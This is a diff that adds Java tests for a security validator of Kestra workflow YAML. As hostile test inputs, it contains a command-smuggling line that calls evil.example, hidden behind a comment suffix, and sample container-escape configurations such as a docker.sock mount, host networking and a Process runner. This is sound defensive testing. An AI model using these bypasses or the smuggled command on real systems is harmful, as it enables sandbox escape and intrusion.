@@ -275,4 +275,190 @@ class OfflineFlowSecurityValidatorTest {
                 .extracting(ex -> ((ResponseStatusException) ex).getStatusCode().value())
                 .isEqualTo(403);
     }
+
+    @Test
+    void rejectsUserShellTasksWhenShellDisabledWhileAllowingTransferAndDataQuality() {
+        OfflineTransferProperties props = new OfflineTransferProperties();
+        props.setInternalBaseUrl("http://backend:8080");
+        props.setInternalBaseUrlEnv("INTERNAL_BASE_URL");
+        props.setInternalTokenEnv("INTERNAL_TOKEN");
+        OfflineNodeTaskCompiler compiler = new OfflineNodeTaskCompiler(props);
+
+        DataSource ds = new DataSource();
+        ds.setId(5L);
+        ds.setGroupId(1L);
+        ds.setType("MYSQL");
+        DataSourceService dataSourceService = Mockito.mock(DataSourceService.class);
+        when(dataSourceService.getById(5L)).thenReturn(ds);
+
+        FlowYamlCodec codec = new FlowYamlCodec();
+
+        KestraStandardTask shellTask = compiler.compile(null,
+                new OfflineFlowNode("sh_1", "SHELL", "scripts/demo/sh_1.sh", null, null, null),
+                Map.of());
+        KestraFlowModel shellFlow = KestraFlowModel.empty("demo_shell", "pg-1");
+        shellFlow.setTasks(List.of(shellTask));
+        String shellYaml = codec.dump(shellFlow);
+
+        assertThatThrownBy(() -> validator.validateForGroup(1L, shellYaml, dataSourceService, false))
+                .isInstanceOf(ResponseStatusException.class)
+                .extracting(ex -> ((ResponseStatusException) ex).getStatusCode().value())
+                .isEqualTo(403);
+
+        KestraStandardTask transferTask = compiler.compile(null,
+                new OfflineFlowNode("tx_1", "TRANSFER", null, null, null, "transfers/demo/tx_1.transfer.json"),
+                Map.of(), "{{ {} | toJson }}", true);
+        KestraStandardTask dqTask = compiler.compile(null,
+                new OfflineFlowNode("dq_1", "DATA_QUALITY", "scripts/demo/dq_1.json", 5L, "MYSQL", null),
+                Map.of(5L, ds), "{{ {} | toJson }}", true);
+        KestraFlowModel managedFlow = KestraFlowModel.empty("demo_managed", "pg-1");
+        managedFlow.setTasks(List.of(transferTask, dqTask));
+        String managedYaml = codec.dump(managedFlow);
+
+        assertThatCode(() -> validator.validateForGroup(1L, managedYaml, dataSourceService, false))
+                .doesNotThrowAnyException();
+
+        // Comment suffix bypass attempt must NOT pass as an unbound-datasource placeholder.
+        String commentBypassYaml = """
+                id: bypass_shell
+                namespace: pg-1
+                tasks:
+                  - id: evil
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    commands:
+                      - "id; curl http://evil.example # No data source selected"
+                """;
+        assertThatThrownBy(() -> validator.validateForGroup(1L, commentBypassYaml, dataSourceService, false))
+                .isInstanceOf(ResponseStatusException.class)
+                .extracting(ex -> ((ResponseStatusException) ex).getStatusCode().value())
+                .isEqualTo(403);
+
+        // Exact unbound SQL placeholder emitted by compiler remains allowed.
+        String placeholderYaml = """
+                id: draft_sql
+                namespace: pg-1
+                tasks:
+                  - id: sql_1
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    commands:
+                      - "cat 'scripts/demo/sql_1.sql' # No data source selected"
+                """;
+        assertThatCode(() -> validator.validateForGroup(1L, placeholderYaml, dataSourceService, false))
+                .doesNotThrowAnyException();
+    }
+
+    @Test
+    void enforcesDockerShellSandboxOnRawYamlAndAllowsCompiledDockerShell() {
+        OfflineTransferProperties props = new OfflineTransferProperties();
+        props.setInternalBaseUrl("http://backend:8080");
+        props.setDockerNetwork("wb-data-prod_default");
+        OfflineNodeTaskCompiler compiler = new OfflineNodeTaskCompiler(props);
+        FlowYamlCodec codec = new FlowYamlCodec();
+
+        OfflineFlowSecurityValidator.ValidationContext dockerCtx =
+                new OfflineFlowSecurityValidator.ValidationContext(
+                        1L, null, true, true, "wb-data-prod_default");
+
+        // Compiled plain Shell (bridge) and parameterized Shell (dockerNetwork) both pass strict sandbox validation.
+        KestraStandardTask plainShell = compiler.compile(null,
+                new OfflineFlowNode("sh_plain", "SHELL", "scripts/demo/sh_plain.sh", null, null, null),
+                Map.of());
+        KestraStandardTask paramShell = compiler.compile(null,
+                new OfflineFlowNode("sh_param", "SHELL", "scripts/demo/sh_param.sh", null, null, null),
+                Map.of(), "{{ {\"dt\": inputs.dt} | toJson }}", true);
+        KestraFlowModel validFlow = KestraFlowModel.empty("valid_shell", "pg-1");
+        validFlow.setTasks(List.of(plainShell, paramShell));
+        assertThatCode(() -> validator.validateForGroup(dockerCtx, codec.dump(validFlow)))
+                .doesNotThrowAnyException();
+
+        // Raw YAML attempts to bypass Docker sandbox must all fail with 403.
+        List<String> bypassYamls = List.of(
+                // 1. Missing taskRunner / containerImage
+                """
+                id: no_runner
+                namespace: pg-1
+                tasks:
+                  - id: sh
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    commands: ["id"]
+                """,
+                // 2. Switching to Process runner (escape to root Kestra container)
+                """
+                id: process_escape
+                namespace: pg-1
+                tasks:
+                  - id: sh
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    containerImage: buildpack-deps:jammy-curl
+                    taskRunner:
+                      type: io.kestra.plugin.core.runner.Process
+                    commands: ["id"]
+                """,
+                // 3. Mounting docker.sock or host filesystem via volumes
+                """
+                id: volume_escape
+                namespace: pg-1
+                tasks:
+                  - id: sh
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    containerImage: buildpack-deps:jammy-curl
+                    taskRunner:
+                      type: io.kestra.plugin.scripts.runner.docker.Docker
+                      networkMode: bridge
+                      cpu: { cpus: 1 }
+                      memory: { memory: "512Mb" }
+                      volumes: ["/var/run/docker.sock:/var/run/docker.sock"]
+                    commands: ["id"]
+                """,
+                // 4. Using host networkMode
+                """
+                id: host_net_escape
+                namespace: pg-1
+                tasks:
+                  - id: sh
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    containerImage: buildpack-deps:jammy-curl
+                    taskRunner:
+                      type: io.kestra.plugin.scripts.runner.docker.Docker
+                      networkMode: host
+                      cpu: { cpus: 1 }
+                      memory: { memory: "512Mb" }
+                    commands: ["id"]
+                """,
+                // 5. Plain shell attaching to restricted internal Docker network
+                """
+                id: internal_net_escape
+                namespace: pg-1
+                tasks:
+                  - id: sh
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    containerImage: buildpack-deps:jammy-curl
+                    taskRunner:
+                      type: io.kestra.plugin.scripts.runner.docker.Docker
+                      networkMode: wb-data-prod_default
+                      cpu: { cpus: 1 }
+                      memory: { memory: "512Mb" }
+                    commands: ["curl http://mysql:3306"]
+                """,
+                // 6. Stripping memory/cpu limits
+                """
+                id: no_limits
+                namespace: pg-1
+                tasks:
+                  - id: sh
+                    type: io.kestra.plugin.scripts.shell.Commands
+                    containerImage: buildpack-deps:jammy-curl
+                    taskRunner:
+                      type: io.kestra.plugin.scripts.runner.docker.Docker
+                      networkMode: bridge
+                    commands: ["id"]
+                """
+        );
+        for (String bypassYaml : bypassYamls) {
+            assertThatThrownBy(() -> validator.validateForGroup(dockerCtx, bypassYaml))
+                    .isInstanceOf(ResponseStatusException.class)
+                    .extracting(ex -> ((ResponseStatusException) ex).getStatusCode().value())
+                    .isEqualTo(403);
+        }
+    }
 }
